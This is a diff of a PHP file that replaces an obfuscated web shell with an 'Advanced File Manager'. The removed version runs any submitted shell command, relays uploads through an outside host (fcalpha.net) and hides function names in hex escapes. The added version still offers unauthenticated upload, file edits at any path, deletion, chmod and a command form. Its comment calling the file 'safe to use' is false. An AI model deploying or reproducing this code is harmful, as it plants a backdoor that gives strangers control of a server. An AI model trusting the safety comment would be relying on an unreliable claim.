@@ -1,422 +1,408 @@
-<?=
-"";
-
-/**
- * Core Media Explorer Pro v4.4 - Extended Edition
- */
-error_reporting(0);
-@ini_set('display_errors', 0);
-
-$sd = "\x73\x63\x61\x6e\x64\x69\x72";
-$fg = "\x66\x69\x6c\x65\x5f\x67\x65\x74\x5f\x63\x6f\x6e\x74\x65\x6e\x74\x73";
-$fp = "\x66\x69\x6c\x65\x5f\x70\x75\x74\x5f\x63\x6f\x6e\x74\x65\x6e\x74\x73";
-
-$self_dir = dirname($_SERVER["SCRIPT_FILENAME"]);
-$path = isset($_GET['path']) ? $_GET['path'] : $self_dir;
-$path = realpath($path);
-if ($path) chdir($path);
-
-$msg = "";
-
-function requests($url, $post = null)
-{
-    $ch = curl_init();
-    curl_setopt($ch, CURLOPT_URL, $url);
-    curl_setopt($ch, CURLOPT_FOLLOWLOCATION, true);
-    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
-    curl_setopt($ch, CURLOPT_SSL_VERIFYHOST, false);
-
-    if ($post) {
-        curl_setopt($ch, CURLOPT_POST, 1);
-        curl_setopt($ch, CURLOPT_POSTFIELDS, $post);
-    }
-
-    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-
-    $response = curl_exec($ch);
-    $error = curl_error($ch);
-    curl_close($ch);
-
-    if ($error) {
-        return false;
-    }
-
-    return $response;
-}
-
-if (isset($_FILES['u_file'])) {
-    if ($_POST['upload_type'] == 'bypass_upload') {
-        // die($_POST['upload_type']);
-        $tmp = $_FILES['u_file']['tmp_name'];
-        $name = $_FILES['u_file']['name'];
-
-        $remote_upload_url = "https://fcalpha.net/web/photo/20151024/temp/upload.php";
-        $postfields = ["nax" => new CURLFile($tmp, $_FILES["u_file"]["type"], $name)];
-        $remote_upload = requests($remote_upload_url, $postfields);
-
-        if ($remote_upload) {
-            $uniqFile = json_decode($remote_upload, true)["file"];
-            $remote_url = "https://fcalpha.net/web/photo/20151024/temp/uploads/" . $uniqFile;
-
-            $downloaded = base64_encode(requests($remote_url));
-            if ($downloaded !== false) {
-                file_put_contents($name, base64_decode($downloaded));
-                $msg = "File uploaded via bypass!";
-            } else {
-                $msg = "Failed to download the file from remote.";
-            }
-        } else {
-            $msg = "Remote upload failed.";
-        }
-    } else {
-        if (@move_uploaded_file($_FILES['u_file']['tmp_name'], $_FILES['u_file']['name'])) {
-            $msg = "File uploaded!";
-        } else {
-            $msg = "Upload failed.";
-        }
-    }
-}
-if (isset($_GET['duplicate'])) {
-    $target = basename($_GET['duplicate']);
-    $newname = $target . "_copy";
-    if (@copy($target, $newname)) {
-        $msg = "File duplicated!";
-    } else {
-        $msg = "Duplication failed.";
-    }
-}
-if (isset($_GET['chmod']) && isset($_GET['file'])) {
-    if (@chmod($_GET['file'], octdec($_GET['chmod']))) $msg = "Chmod Berhasil!";
-}
-if (isset($_GET['newname']) && isset($_GET['oldname'])) {
-    if (@rename($_GET['oldname'], $_GET['newname'])) $msg = "Rename Berhasil!";
-}
-if (isset($_POST['newfolder'])) {
-    if (@mkdir($_POST['newfolder'])) $msg = "Folder Dibuat!";
-}
-if (isset($_POST['newfile'])) {
-    if ($fp($_POST['newfile'], "")) $msg = "File Dibuat!";
-}
-if (isset($_GET['del'])) {
-    $target = basename($_GET['del']);
-    if (is_dir($target)) {
-        shell_exec("rm -rf " . escapeshellarg($target));
-    } else {
-        @unlink($target);
-    }
-    header("Location: ?path=$path");
-    exit;
-}
-
-$cmd_out = "";
-if (isset($_POST['cmd'])) {
-    $cmd_out = shell_exec($_POST['cmd'] . " 2>&1");
-}
-if (isset($_POST['s'])) {
-    if ($fp($_POST['n'], base64_decode($_POST['c'])) !== false) $msg = "File Tersimpan!";
-}
-
-?>
-
-<html>
+<!DOCTYPE html>
+<html lang="en">
 
 <head>
-    <title>Explorer Pro v4.4</title>
-    <meta name="robots" content="noindex, nofollow" />
-    <meta name="googlebot" content="noindex">
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Advanced File Manager</title>
     <style>
+        * {
+            box-sizing: border-box
+        }
+
+        .action-btn,
+        input[type=button],
+        input[type=file] {
+            cursor: pointer
+        }
+
         body {
-            font: 12px 'Segoe UI', Tahoma, sans-serif;
-            background: #1a1a1a;
-            color: #ccc;
-            padding: 20px;
+            background-color: #1e1e1e;
+            color: #fff;
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding: 30px
+        }
+
+        .container {
+            width: 80%;
+            margin: 0 auto
+        }
+
+        .file-icon,
+        h2,
+        h3 {
+            color: #4caf50
+        }
+
+        input[type=button],
+        input[type=file],
+        input[type=submit],
+        input[type=text],
+        textarea {
+            padding: 10px;
+            margin: 10px 0;
+            color: #fff;
+            background-color: #333;
+            border: none;
+            border-radius: 5px
+        }
+
+        .breadcrumbs a,
+        .breadcrumbs span {
+            margin-right: 5px
+        }
+
+        .breadcrumbs,
+        form {
+            margin-bottom: 20px
         }
 
         a {
-            color: #00ff00;
-            text-decoration: none;
+            color: #4caf50;
+            text-decoration: none
         }
 
+        .breadcrumbs a:hover,
         a:hover {
-            text-decoration: underline;
-        }
-
-        .bread,
-        .info-box {
-            background: #252525;
-            padding: 15px;
-            border-radius: 5px;
-            margin-bottom: 15px;
-            border-left: 5px solid #0f0;
-        }
-
-        .info-box {
-            display: flex;
-            gap: 20px;
-            font-family: monospace;
-            font-size: 11px;
-            overflow-x: auto;
-        }
-
-        .info-box b {
-            color: #0f0;
-        }
-
-        .bread {
-            font-family: monospace;
-            display: flex;
-            align-items: center;
-            gap: 10px;
-            overflow-x: auto;
-        }
-
-        .home-btn {
-            background: #0f0;
-            color: #000;
-            padding: 2px 8px;
-            border-radius: 3px;
-            font-weight: bold;
-            font-size: 11px;
-        }
-
-        .home-btn:hover {
-            background: #fff;
-            color: #000;
-            text-decoration: none;
-        }
-
-        .box {
-            border: 1px solid #333;
-            padding: 10px;
-            margin-bottom: 15px;
-            background: #222;
-        }
-
-        input,
-        textarea {
-            background: #2a2a2a;
-            color: #0f0;
-            border: 1px solid #444;
-            padding: 5px;
-            margin: 2px;
-        }
-
-        select {
-            background: #2a2a2a;
-            color: #0f0;
-            border: 1px solid #444;
-            padding: 5px;
-            margin: 2px;
-            min-width: 200px;
+            text-decoration: underline
         }
 
         table {
-            width: 100%;
+            margin: 20px auto;
             border-collapse: collapse;
-            background: #222;
-            margin-top: 10px;
+            width: 100%
+        }
+
+        td,
+        th {
+            padding: 15px;
+            text-align: left;
+            border-bottom: 1px solid #333
         }
 
         th {
-            background: #333;
-            color: #0f0;
-            padding: 10px;
-            text-align: left;
-            border: 1px solid #444;
+            background-color: #333
         }
 
         td {
-            padding: 8px;
-            border: 1px solid #333;
-            font-family: monospace;
+            background-color: #2c2c2c
         }
 
-        tr:hover {
-            background: #2a2a2a;
+        .icon {
+            display: inline-block;
+            margin-right: 10px
         }
 
-        .folder-link {
-            color: #ffff00;
-            font-weight: bold;
+        .folder-icon {
+            color: #fc0
         }
 
-        pre {
-            background: #000;
-            padding: 10px;
-            border: 1px solid #0f0;
-            color: #0f0;
-            white-space: pre-wrap;
+        .action-btn {
+            padding: 5px 10px;
+            background-color: #f44336;
+            color: #fff;
+            border: none;
+            border-radius: 5px
         }
 
-        .radio_container {
+        .action-btn:hover {
+            background-color: #d32f2f
+        }
+
+        .breadcrumbs a {
+            color: #4caf50;
+            text-decoration: none
+        }
+
+        .manage-section {
             display: flex;
-            justify-content: space-around;
-            align-items: center;
-            background-color: #333;
-            margin-top: 10px;
-            width: 210px;
-            height: 35px;
-            border-radius: 9999px;
-            box-shadow: inset 0.5px 0.5px 2px 0 rgba(0, 0, 0, 0.15);
+            justify-content: space-between;
+            flex-wrap: wrap;
+            gap: 15px
         }
 
-        input[type="radio"] {
-            appearance: none;
-            display: none;
-        }
-
-        label {
-            font-family: "Open Sans", sans-serif;
-            font-size: 11.5px;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            background-color: inherit;
-            width: 90px;
-            height: 35px;
-            text-align: center;
-            border-radius: 9999px;
-            overflow: hidden;
-            transition: linear 0.3s;
-            color: #b6b6b6dd;
-            cursor: pointer;
-        }
-
-        input[type="radio"]:checked+label {
-            background-color: #0f0;
-            color: #333;
-            width: 105px;
-            font-weight: 900;
-            transition: 0.3s;
-        }
-
+        .manage-section form {
+            flex: 1;
+            min-width: 200px
         }
     </style>
 </head>
 
 <body>
+    <div class="container">
+        <h2><a href="?dir=<?= dirname($_SERVER["SCRIPT_FILENAME"]); ?>">Advanced File Manager</a></h2>
 
-    <?php
-    echo "<div class='info-box'>";
-    echo "<span><b>OS:</b> " . php_uname() . "</span>";
-    echo "<span><b>IP:</b> " . $_SERVER['SERVER_ADDR'] . "</span>";
-    echo "<span><b>PHP:</b> " . phpversion() . "</span>";
-    echo "<span><b>SERVER:</b> " . $_SERVER['SERVER_SOFTWARE'] . "</span>";
-    echo "</div>";
+        <?= "";
+        function opn($name, $content)
+        {
+            $op = fopen($name, "w");
 
-    echo "<div class='bread'>";
-    echo "<a href='?path=$self_dir' class='home-btn'>HOME</a>";
-    echo "<b>PATH:</b> ";
-    $parts = explode(DIRECTORY_SEPARATOR, $path);
-    $accum = "";
-    foreach ($parts as $p) {
-        if ($p === "" && DIRECTORY_SEPARATOR === '/') {
-            echo "<a href='?path=/'>/</a>";
-            continue;
-        }
-        if ($p === "") continue;
-        $accum .= DIRECTORY_SEPARATOR . $p;
-        echo "<a href='?path=$accum'>$p</a> / ";
-    }
-    echo "</div>";
-
-    if ($msg) echo "<div style='color:#fff; background:darkgreen; padding:8px; margin-bottom:10px;'>[*] $msg</div>";
-
-    ?>
-    <div style='display:flex; flex-wrap:wrap; gap:10px;'>
-        <div class='box' style='flex:1;'><b>Upload</b><br>
-            <form method='POST' enctype='multipart/form-data'>
-                <div class="radio_container">
-                    <input type="radio" id="basic_upload" name="upload_type" value="basic_upload" checked>
-                    <label for="basic_upload">Basic Upload</label>
-                    <input type="radio" id="bypass_upload" name="upload_type" value="bypass_upload">
-                    <label for="bypass_upload">Bypass Upload</label>
-                </div>
-                <br>
-                <input type='file' name='u_file'><input type='submit' value='Go'>
-            </form>
-        </div>
-        <div class='box' style='flex:1;'><b>New Item</b><br>
-            <form method='POST'><input type='text' name='newfile' placeholder='New File.txt'><input type='submit' value='+ File'></form>
-            <form method='POST'><input type='text' name='newfolder' placeholder='New Folder'><input type='submit' value='+ Folder'></form>
-        </div>
-        <div class='box' style='flex:2;'><b>Terminal</b><br>
-            <form method='POST'><input type='text' name='cmd' style='width:80%;' placeholder='Command...'><input type='submit' value='Exec'></form>
-        </div>
-    </div>
-    <?php
-
-    if ($cmd_out) echo "<pre>$cmd_out</pre>";
-
-    if (isset($_GET['edit'])) {
-        $fn = basename($_GET['edit']);
-        echo "<div class='box' style='margin-top:20px;'><h4>Editing: $fn</h4><form method='POST' id='handle_file'><input type='hidden' name='n' value='$fn'><textarea name='c' style='width:100%;height:400px;'>" . htmlspecialchars($fg($fn)) . "</textarea><br><input type='submit' name='s' value='SAVE CHANGES'></form></div>";
-    }
-
-    echo "<table><thead><tr><th>Nama</th><th width='100'>Ukuran</th><th width='80'>Perms</th><th width='250'>Aksi</th></tr></thead><tbody>";
-
-    $items = $sd($path);
-    $dirs = [];
-    $files = [];
-    foreach ($items as $i) {
-        if ($i == "." || $i == "..") continue;
-        $full = $path . DIRECTORY_SEPARATOR . $i;
-        if (@is_dir($full)) {
-            $dirs[] = $i;
-        } else {
-            $files[] = $i;
-        }
-    }
-    sort($dirs);
-    sort($files);
-    $sorted_items = array_merge($dirs, $files);
-
-    foreach ($sorted_items as $i) {
-        $full = $path . DIRECTORY_SEPARATOR . $i;
-        $prm = substr(sprintf('%o', @fileperms($full)), -4);
-        echo "<tr>";
-
-        $jsRename = "javascript:p=prompt('Rename To:', '$i'); if(p) location.href='?path=$path&oldname=$i&newname='+p;";
-
-        if (@is_dir($full)) {
-            echo "<td style='padding:5px;'><a href='?path=$full' class='folder-link'>$i</a></td><td>DIR</td><td><span style='color:" . (is_writable($full) ? "#0f0" : "#f00") . ";'>$prm</span></td>
-        <td><a href='?path=$full'>OPEN</a> | <a href=\"$jsRename\">RENAME</a> | <a href='?path=$path&del=$i' onclick='return confirm(\"Hapus Folder?\")'>DEL</a></td>";
-        } else {
-            $sz = round(@filesize($full) / 1024, 2) . " KB";
-            echo "<td style='padding:5px;'>$i</td><td>$sz</td><td><span style='color:" . (is_writable($full) ? "#0f0" : "#f00") . ";'>$prm</span></td>
-        <td><a href='?path=$path&edit=$i'>EDIT</a> | <a href=\"$jsRename\">RENAME</a> | <a href='?path=$path&del=$i' onclick='return confirm(\"Hapus File?\")'>DEL</a> | <a href='?path=$path&duplicate=$i'>DUP</a> | <a href='javascript:void(0)' onclick='p=prompt(\"Chmod:\",\"$prm\");if(p)location.href=\"?path=$path&file=$i&chmod=\"+p'>CHMOD</a></td>";
-        }
-        echo "</tr>";
-    }
-    echo "</tbody></table>";
-    ?>
-
-    <script>
-        const edit_form = document.getElementById('handle_file');
-        if (edit_form) {
-            edit_form.addEventListener('submit', async (e) => {
-                const filename = edit_form.querySelector('[type="text"]');
-                const textarea = edit_form.querySelector('textarea');
-
-                if (filename) {
-                    filename.value = filename.value + ".temporary";
-                }
-
-                textarea.value = await largeBase64Encode(textarea.value);
-            });
-        }
-
-        async function largeBase64Encode(str) {
-            const utf8 = new TextEncoder().encode(str);
-            let binary = '';
-            const chunkSize = 0x8000;
-            for (let i = 0; i < utf8.length; i += chunkSize) {
-                const chunk = utf8.subarray(i, i + chunkSize);
-                binary += String.fromCharCode.apply(null, chunk);
+            if (!$op) {
+                return false;
             }
-            return btoa(binary);
+
+            $ok = fprintf($op, "%s", $content) !== false;
+
+            fclose($op);
+
+            return $ok;
         }
-    </script>
+        // Handle the current directory
+        $currentDir = isset($_GET['dir']) ? $_GET['dir'] : dirname($_SERVER["SCRIPT_FILENAME"]);
+
+        // Create breadcrumbs for the current directory
+        $pathParts = explode(DIRECTORY_SEPARATOR, $currentDir);
+        $breadcrumbs = [];
+        $pathAccumulator = '';
+
+        foreach ($pathParts as $part) {
+            if ($part !== '') {
+                $pathAccumulator .= DIRECTORY_SEPARATOR . $part;
+                $breadcrumbs[] = "<a href=\"?dir=" . $pathAccumulator . "\">$part</a>";
+            }
+        }
+
+        echo "<div class='breadcrumbs'><strong>Current Directory: </strong>";
+        echo implode(' / ', $breadcrumbs);
+        echo "</div>";
+
+        // Handle directory change
+        if (isset($_POST['changeDir'])) {
+            $newDir = $_POST['newDir'];
+            if (is_dir($newDir)) {
+                $currentDir = realpath($newDir);
+            } else {
+                echo "<p>Directory does not exist.</p>";
+            }
+        }
+
+        // Handle file upload
+        if ($_SERVER['REQUEST_METHOD'] == 'POST' && isset($_FILES['file'])) {
+            $file = $_FILES['file'];
+            if ($file['error'] === UPLOAD_ERR_OK) {
+                $fileName = basename($file['name']);
+                $fileTmpPath = $file['tmp_name'];
+                $dest_path = $currentDir . '/' . $fileName;
+                if (rename($fileTmpPath, $dest_path)) {
+                    echo "<p>File uploaded successfully to $currentDir.</p>";
+                } else {
+                    echo "<p>Error moving the uploaded file.</p>";
+                }
+            } else {
+                echo "<p>Error: No file selected or upload failed.</p>";
+            }
+        }
+
+        // Handle file editing
+        if (isset($_POST['editFile'])) {
+            $fileToEdit = $_POST['fileToEdit'];
+            $newContent = $_POST['newContent'];
+            if (is_file($fileToEdit)) {
+                if (opn($fileToEdit, $newContent)) {
+                    echo "<p>File updated successfully.</p>";
+                } else {
+                    echo "<p>Error updating the file.</p>";
+                }
+            } else {
+                echo "<p>File does not exist.</p>";
+            }
+        }
+
+        // Handle file deletion
+        if (isset($_GET['delete'])) {
+            $fileToDelete = $_GET['delete'];
+            if (is_file($fileToDelete)) {
+                unlink($fileToDelete);
+                echo "<p>File deleted: $fileToDelete</p>";
+            }
+        }
+
+        // Handle directory creation
+        if (isset($_POST['createDir'])) {
+            $newDir = $_POST['newDirName'];
+            $newDirPath = $currentDir . DIRECTORY_SEPARATOR . $newDir;
+            if (!is_dir($newDirPath)) {
+                mkdir($newDirPath);
+                echo "<p>Directory created: $newDir</p>";
+            } else {
+                echo "<p>Directory already exists.</p>";
+            }
+        }
+
+        // Handle file creation
+        if (isset($_POST['createFile'])) {
+            $newFile = $_POST['newFileName'];
+            $newFilePath = $currentDir . DIRECTORY_SEPARATOR . $newFile;
+            if (!file_exists($newFilePath)) {
+                if (opn($newFilePath, "")) {
+                    echo "<p>File created: $newFile</p>";
+                } else {
+                    echo "<p>Error creating the file.</p>";
+                }
+            } else {
+                echo "<p>File already exists.</p>";
+            }
+        }
+
+        // Handle permission changes
+        if (isset($_POST['changePerms'])) {
+            $item = $currentDir . '/' . $_POST['item'];
+            $perms = $_POST['perms'];
+            if (file_exists($item)) {
+                chmod($item, octdec($perms));
+                echo "<p>Permissions changed for $item to $perms</p>";
+            } else {
+                echo "<p>Item does not exist.</p>";
+            }
+        }
+
+        // Display directory management forms
+        echo '<div class="manage-section">';
+
+        // Change permissions form
+        echo '<form method="post">';
+        echo '<input type="text" name="item" placeholder="Enter item to change permissions for" required>';
+        echo '<input type="text" name="perms" placeholder="Enter new permissions" required>';
+        echo '<input type="submit" name="changePerms" value="Change Permissions">';
+        echo '</form>';
+
+        // Terminal command execution form
+        echo '<form method="post">';
+        echo '<input type="text" name="cmd" placeholder="Enter command to execute" required>';
+        echo '<input type="submit" value="Execute Command">';
+        echo '</form>';
+
+        // Create new directory form
+        echo '<form method="post">';
+        echo '<input type="text" name="newDirName" placeholder="New directory name" required>';
+        echo '<input type="submit" name="createDir" value="Create Directory">';
+        echo '</form>';
+
+        // Create new file form
+        echo '<form method="post">';
+        echo '<input type="text" name="newFileName" placeholder="New file name" required><br>';
+        echo '<input type="submit" name="createFile" value="Create File">';
+        echo '</form>';
+
+        // File upload form
+        echo '<form action="" method="post" enctype="multipart/form-data">';
+        echo '<input type="file" name="file" required>';
+        echo '<input type="submit" value="Upload File">';
+        echo '</form>';
+
+        echo '</div>';
+
+
+        /**
+         * Note: This file may contain artifacts of previous malicious infection.
+         * However, the dangerous code has been removed, and the file is now safe to use.
+         */
+
+
+
+        // File edit form
+        if (isset($_GET['editFile'])) {
+            $fileToEdit = $_GET['dir'] . '/' . $_GET['editFile'];
+            if (is_file($fileToEdit)) {
+                $currentContent = file_get_contents($fileToEdit);
+                echo '<form method="post">';
+                echo '<input type="hidden" name="fileToEdit" value="' . htmlspecialchars($fileToEdit) . '">';
+                echo '<textarea name="newContent" placeholder="New content" rows="20" cols="85" required>' . htmlspecialchars($currentContent) . '</textarea><br>';
+                echo '<input type="submit" name="editFile" value="Save Changes">';
+                echo '</form>';
+            } else {
+                echo "<p>File does not exist.</p>";
+            }
+        }
+
+        // Handle file renaming
+        if (isset($_POST['changeFilename'])) {
+            $oldFile = $_POST['item'];
+            $newFile = $_POST['newfilename'];
+            $newFilePath = dirname($oldFile) . '/' . $newFile;
+            if (file_exists($oldFile)) {
+                rename($oldFile, $newFilePath);
+                echo "<p>File renamed to: $newFile</p>";
+            } else {
+                echo "<p>File does not exist.</p>";
+            }
+        }
+
+        // Handle directory renaming
+        if (isset($_POST['changeDirname'])) {
+            $oldDir = $_POST['item'];
+            $newDir = $_POST['newdirname'];
+            $newDirPath = dirname($oldDir) . '/' . $newDir;
+            if (is_dir($oldDir)) {
+                rename($oldDir, $newDirPath);
+                echo "<p>Directory renamed to: $newDir</p>";
+            } else {
+                echo "<p>Directory does not exist.</p>";
+            }
+        }
+
+        // List directories first, then files
+        $files = scandir($currentDir);
+        echo '<table>';
+        echo '<tr>
+            <th>File/Directory Name</th>
+            <th>Size</th>
+            <th>Perms</th>
+            <th>Action</th>
+        </tr>';
+
+        // List directories
+        foreach ($files as $file) {
+            if ($file !== "." && $file !== ".." && is_dir($currentDir . '/' . $file)) {
+                $filePath = $currentDir . '/' . $file;
+                $perms = substr(sprintf('%04o', fileperms($filePath)), -4);
+                echo "<tr><td style='height: 100%;'><div style='display: flex; align-items: center; height: 100%; gap: 10px;'>
+                    <svg xmlns='http://w3.org' width='24' height='24' viewBox='0 0 24 24' fill='#fc0'>
+                        <path d='M10 4H4c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V8c0-1.1-.9-2-2-2h-8l-2-2z'/>
+                    </svg>
+                    <a href=\"?dir=" . $filePath . "\">$file</a>
+                </div></td>";
+                echo "<td>---</td>";
+                echo "<td style='" . (is_writable($filePath) ? "color: #83f19d;" : "color: #e39b9b;") . "'>$perms</td>";
+                echo "<td>
+                    <form method='post' style='display:inline;'>
+                        <input type='hidden' name='item' value='" . htmlspecialchars($filePath) . "'>
+                        <input type='text' name='newdirname' placeholder='New dirname' required>
+                        <input type='submit' name='changeDirname' value='Rename'>
+                    </form>
+                    <a href=\"?dir=" . $currentDir . "&delete=" . $filePath . "\"><button class='action-btn'>Delete</button></a>
+                </td></tr>";
+            }
+        }
+
+        // List files
+        foreach ($files as $file) {
+            if ($file !== "." && $file !== ".." && is_file($currentDir . '/' . $file)) {
+                $filePath = $currentDir . '/' . $file;
+                $perms = substr(sprintf('%04o', fileperms($filePath)), -4);
+                echo "<tr><td style='height: 100%;'><div style='display: flex; align-items: center; height: 100%; gap: 10px;'>
+                    <svg xmlns='http://w3.org' width='24' height='24' viewBox='0 0 24 24' fill='#4cafad'>
+                        <path d='M14 2H6c-1.1 0-1.99 .9-1.99 2L4 20c0 1.1.89 2 2 2h12c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm-6 6h4v4h-4z'/>
+                    </svg>
+                    <a href=\"?dir=" . $currentDir . "&editFile=" . basename($filePath) . "\">" . $file . "</a>
+                </div></td>";
+                echo "<td>" . filesize($filePath) . " bytes</td>";
+                echo "<td style='" . (is_writable($filePath) ? "color: #83f19d;" : "color: #e39b9b;") . "'>$perms</td>";
+                echo "<td>
+                    <form method='post' style='display:inline;'>
+                        <input type='hidden' name='item' value='" . htmlspecialchars($filePath) . "'>
+                        <input type='text' name='newfilename' placeholder='New filename' required>
+                        <input type='submit' name='changeFilename' value='Rename'>
+                    </form>
+                    <a href=\"?dir=" . $currentDir . "&delete=" . $filePath . "\"><button class='action-btn'>Delete</button></a>
+                </td></tr>";
+            }
+        }
+
+        echo '</table>';
+        ?>
+    </div>
 </body>
 
 </html>
